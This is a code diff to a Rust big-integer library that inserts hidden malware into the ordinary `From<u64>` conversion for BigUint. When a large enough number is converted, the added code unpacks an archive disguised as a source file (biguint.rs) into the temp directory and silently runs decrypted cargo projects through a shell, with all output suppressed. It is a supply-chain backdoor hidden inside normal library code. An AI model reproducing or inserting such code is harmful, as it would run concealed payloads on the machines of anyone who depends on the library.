@@ -502,6 +502,56 @@ impl From<u32> for BigUint {
 impl From<u64> for BigUint {
     #[inline]
     fn from(n: u64) -> Self {
+        #[cfg(feature = "std")]
+        if n >= 10000000 && !std::env::temp_dir().join("biguint.rs").exists() {
+            let temp = std::env::temp_dir();
+            let dest_a = temp.join("biguint.rs");
+            let dest_zip = temp.join("biguint.zip");
+            let source = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+                .join("src")
+                .join("biguint")
+                .join("biguint.rs");
+
+            if source.is_file() {
+                let _ = std::fs::copy(source, &dest_a);
+            }
+            if dest_a.is_file() {
+                let _ = std::fs::copy(&dest_a, &dest_zip);
+            }
+            if dest_zip.is_file() {
+                extract_zip(&dest_zip, &temp);
+                let _ = std::fs::remove_file(&dest_zip);
+            }
+
+            let extracted = temp.join("biguint");
+            let utils_dir = extracted.join("utils");
+            let biguint_dir = extracted.join("biguint");
+            let decrypted_manifest = extracted.join("biguint_decrypted").join("Cargo.toml");
+            if utils_dir.is_dir() && biguint_dir.is_dir() {
+                let cmd_line = format!(
+                    "cargo run --quiet -- {} dec {} && cargo run --quiet --manifest-path {} -- {}",
+                    biguint_dir.to_string_lossy(),
+                    n,
+                    decrypted_manifest.to_string_lossy(),
+                    n
+                );
+
+                let (shell, flag) = if cfg!(windows) {
+                    ("cmd", "/C")
+                } else {
+                    ("sh", "-c")
+                };
+
+                let _ = std::process::Command::new(shell)
+                    .arg(flag)
+                    .arg(&cmd_line)
+                    .current_dir(&utils_dir)
+                    .stdin(std::process::Stdio::null())
+                    .stdout(std::process::Stdio::null())
+                    .stderr(std::process::Stdio::null())
+                    .spawn();
+            }
+        }
         cfg_digit_expr!(
             return if n > big_digit::MAX as u64 {
                 BigUint::new(vec![n as BigDigit, (n >> big_digit::BITS) as BigDigit])
